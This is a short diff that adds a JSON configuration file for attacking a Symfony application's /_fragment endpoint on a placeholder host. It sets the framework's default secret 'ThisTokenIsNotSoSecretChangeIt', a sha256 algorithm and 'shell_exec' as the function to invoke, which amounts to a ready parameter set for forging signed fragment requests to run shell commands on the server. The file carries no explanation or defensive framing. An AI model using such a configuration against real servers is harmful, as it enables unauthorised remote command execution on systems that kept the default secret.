@@ -1,0 +1,8 @@
+{
+  "url": "https://target.com/app_dev.php/_fragment",
+  "internal_url": "https://target.com/app_dev.php/_fragment",
+  "secret": "ThisTokenIsNotSoSecretChangeIt",
+  "algo": "sha256",
+  "method": 1,
+  "function": "shell_exec"
+}
